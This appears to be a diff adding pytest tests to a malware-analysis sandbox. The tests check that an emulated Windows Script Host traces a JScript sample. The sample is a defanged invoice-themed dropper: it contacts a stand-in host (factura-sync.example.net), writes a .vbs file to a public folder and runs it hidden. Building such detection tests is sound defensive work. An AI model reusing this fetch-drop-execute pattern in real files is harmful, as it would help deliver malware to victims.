@@ -157,3 +157,33 @@ def test_powershell_runs_without_dotnet_wx_and_a_killed_tool_is_an_error(env, tm
     assert "SIGXFSZ" in res["tool_error"] and "file-size limit" in res["tool_error"]
     t = trace.build(res, tmp_path / "t")
     assert t["errors"] and "box-ps was killed by SIGXFSZ" in t["errors"][-1]["message"]
+
+
+JS_DROPPER = (b"// Factura 2026-0187\r\n"
+              b"var x = new ActiveXObject('MSXML2.XMLHTTP');\r\n"
+              b"x.open('GET', 'https://factura-sync.example.net/pago.php', false); x.send();\r\n"
+              b"var fso = new ActiveXObject('Scripting.FileSystemObject');\r\n"
+              b"var f = fso.CreateTextFile('C:\\\\Users\\\\Public\\\\factura.vbs'); f.Write('MsgBox 1'); f.Close();\r\n"
+              b"new ActiveXObject('WScript.Shell').Run('wscript C:\\\\Users\\\\Public\\\\factura.vbs', 0);\r\n")
+
+
+def test_jscript_in_the_own_wsh_model(env, monkeypatch) -> None:
+    """Without box-js in the image the own WSH / ActiveX model (STPyV8) runs the script."""
+    pytest.importorskip("STPyV8")
+    monkeypatch.setattr(runs, "XTOOLS", dict(runs.XTOOLS, boxjs=str(env / "missing.js")))
+    r, t = _run(env, JS_DROPPER, "factura.js")
+    assert r["result"]["tool"] == "wsh-model"
+    apis = [c["api"] for c in t["calls"]]
+    assert any(a.endswith(".Run") for a in apis)
+    assert any(p["command_line"].startswith("wscript C:\\Users\\Public\\factura.vbs") for p in t["processes"])
+    assert any(d["name"].endswith("_factura.vbs") for d in t["dumps"])
+    assert any(n.get("url") == "https://factura-sync.example.net/pago.php" for n in t["network"])
+
+
+def test_own_model_compared_with_box_js(env) -> None:
+    pytest.importorskip("STPyV8")
+    r, _t = _run(env, JS_DROPPER, "factura.js")
+    assert r["result"]["tool"] == "box-js" and r["result"].get("wsh_model")
+    cmp = r["result"]["boxjs_compare"]
+    assert set(cmp) == {"both", "only_boxjs", "only_docutracex"}
+    assert "https://factura-sync.example.net/pago.php" in cmp["both"] + cmp["only_docutracex"]
